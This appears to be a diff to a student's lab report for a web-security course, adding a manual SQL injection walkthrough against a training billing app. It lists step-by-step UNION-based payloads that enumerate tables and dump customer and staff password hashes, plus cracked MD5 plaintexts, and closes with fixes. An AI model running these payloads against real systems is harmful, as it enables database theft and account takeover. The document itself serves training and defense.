@@ -13,8 +13,8 @@
 | 3 | Recon: Information Disclosure | ✅ Done | Elective |
 | 4 | Reflected XSS | ✅ Done | Elective |
 | 5 | SQLi Authentication Bypass | ✅ Done | **Required** |
-| 8 | Verbose SQLi Extraction | ⏳ In progress | Elective |
-| 10 | sqlmap Automation | ⬜ | **Required** |
+| 8 | Verbose SQLi Extraction | ✅ Done | Elective |
+| 10 | sqlmap Automation | ⏳ In progress | **Required** |
 | 13 | Upload Filter Bypass | ⬜ | **Required** |
 
 ---
@@ -281,7 +281,56 @@ SELECT * FROM users WHERE email = '' OR '1'='1'#' AND password = MD5('...') LIMI
 
 ## Task 8: Verbose SQL Injection: Manual Extraction
 
-_Pending_
+**Goal:** Use the injectable, verbose `/lookup?connection=` parameter to pull the whole credential store by hand.
+
+**What the error already told me (Task 4):** `SELECT id, customerId, month, year, units, amount, status FROM bills WHERE customerId = '<input>'`. The query has 7 columns, and the input is inside single quotes. Every payload ends with `-- -`, so the comment swallows the closing quote.
+
+**Steps and results**
+
+| # | Payload (value of `connection=`) | Result |
+|---|---|---|
+| 1 | `4100237811' ORDER BY 7-- -` | Normal page, 24 statements for Marcus |
+| 2 | `4100237811' ORDER BY 8-- -` | `1054 Unknown column '8' in 'order clause'`, so there are **7 columns** |
+| 3 | `' UNION SELECT 1,2,3,4,5,6,7-- -` | Values 1–7 appear in every column (# / Connection ID / Month / Year / Units / Amount / Status) |
+| 4 | `' UNION SELECT 1,table_name,3,4,5,6,7 FROM information_schema.tables WHERE table_schema='electra'-- -` | Tables: `password_resets`, `users`, `admins`, `bills` |
+| 5 | `' UNION SELECT 1,column_name,3,4,5,6,7 FROM information_schema.columns WHERE table_name='users'-- -` | Columns: `id`, `name`, `email`, `password`, `remember_token`, `created_at`, `updated_at`, `customerId`, `address` |
+| 6 | `' UNION SELECT 1,name,email,password,5,6,7 FROM users-- -` | **14 customer rows** (name, email, MD5 hash) |
+| 7 | `' UNION SELECT 1,name,email,password,5,6,7 FROM admins-- -` | **2 staff rows**: Anita Deshmukh, Victor Malone |
+| 8 | `' AND EXTRACTVALUE(1,CONCAT(0x7e,(SELECT version())))-- -` | `1105 Only constant XPATH queries are supported`. This MariaDB version blocks the classic error-based payload |
+
+**Hashes I could identify right away** (verified by computing MD5 of the known password)
+
+| Account | MD5 hash | Plaintext | Source |
+|---|---|---|---|
+| m.holloway@electra.lab (customer) | `482c811da5d5b4bc6d497ffa98491e38` | `password123` | starter account |
+| a.deshmukh@electra.lab (**staff**) | `0192023a7bbd73250516f069df18b500` | `admin123` | install-notes.txt |
+| v.malone@electra.lab (**staff**) | `5fcfd41e547a12215b173ff47fdd3739` | `trustno1` | install-notes.txt |
+| t.bergen@electra.lab (customer) | `5fcfd41e547a12215b173ff47fdd3739` | `trustno1` | **same hash as staff user v.malone** |
+
+**Evidence**
+
+📸 _Drop `T08-01-order-by-7-ok.png` here_: `ORDER BY 7` returns normally
+
+📸 _Drop `T08-02-order-by-8-error.png` here_: `ORDER BY 8` gives "Unknown column '8'", so there are 7 columns
+
+📸 _Drop `T08-03-union-column-placement.png` here_: `UNION SELECT 1..7`, all columns displayed
+
+📸 _Drop `T08-04-tables-information-schema.png` here_: table names from `information_schema.tables`
+
+📸 _Drop `T08-05-users-columns.png` here_: columns of the `users` table
+
+📸 _Drop `T08-06-users-dump.png` here_: all 14 customers' names, emails, and MD5 password hashes
+
+📸 _Drop `T08-07-admins-dump.png` here_: both staff accounts' names, emails, and hashes
+
+📸 _Drop `T08-08-extractvalue-blocked.png` here_: the error-based `EXTRACTVALUE` payload rejected by MariaDB (error 1105)
+
+**What this reveals to an attacker**
+- An **unauthenticated** visitor can read any table in the database. That includes every customer's and every staff member's password hash, plus the `password_resets` table.
+- **Passwords are unsalted MD5.** Identical passwords produce identical hashes, so you can spot reuse by eye: customer Thomas Bergen and staff supervisor Victor Malone share the same hash.
+- **Both staff hashes fall to a simple lookup**, and staff accounts give full control of billing.
+
+**Fix:** Use prepared statements for the `connection` lookup. Give the app's database account least privilege (no reading `admins` or `information_schema` from a public page). Allow only a 10-digit connection ID. Show a generic error page (`APP_DEBUG=false`). Store passwords with bcrypt or argon2id, never plain MD5.
 
 ---
 
